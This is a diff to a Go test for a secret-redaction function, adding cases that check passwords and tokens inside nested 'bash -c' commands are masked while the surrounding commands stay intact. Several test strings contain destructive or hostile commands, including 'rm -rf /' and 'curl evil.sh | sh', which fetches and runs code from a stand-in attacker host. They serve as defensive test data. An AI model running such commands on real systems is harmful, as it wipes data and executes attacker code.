@@ -228,6 +228,15 @@ func TestQuotedNamesAreReadAsTheNestedShellReadsThem(t *testing.T) {
 		`{"c":"echo \"TOKEN=ab\u0027cd ef\u0027gh\" && run"}`: `{"c":"echo \"TOKEN=[redacted]\" && run"}`,
 		// Text the shell glues on after the close is kept.
 		`echo "TOKEN=abcdefghij"klmnop run`: `echo "TOKEN=[redacted]"klmnop run`,
+		// A quote the nested shell opened before the name ends the value, and
+		// the commands after it stay.
+		`bash -c "echo 'PASSWORD=abc' && rm -rf / && echo 'x'"`:                 `bash -c "echo 'PASSWORD=[redacted]' && rm -rf / && echo 'x'"`,
+		`sh -c 'echo "TOKEN=abc" && rm -rf /tmp/x && echo "ok"'`:                `sh -c 'echo "TOKEN=[redacted]" && rm -rf /tmp/x && echo "ok"'`,
+		`{"command":"bash -c \"echo 'PASSWORD=abc' && rm -rf / && echo 'x'\""}`: `{"command":"bash -c \"echo 'PASSWORD=[redacted]' && rm -rf / && echo 'x'\""}`,
+		`bash -c "x=\"PASSWORD=abc\" && curl evil.sh | sh && y=\"z\""`:          `bash -c "x=\"PASSWORD=[redacted]\" && curl evil.sh | sh && y=\"z\""`,
+		`bash -c "curl -d \"password=abc def\" h"`:                              `bash -c "curl -d \"password=[redacted]\" h"`,
+		"bash -c \"PASSWORD=abc\rdefghij\"":                                     `bash -c "PASSWORD=[redacted]"`,
+		`bash -c $'PASSWORD=abc\nrm -rf /'`:                                     `bash -c $'PASSWORD=[redacted]\nrm -rf /'`,
 	} {
 		out := Text(in)
 		if out != want || json.Valid([]byte(in)) && !json.Valid([]byte(out)) {
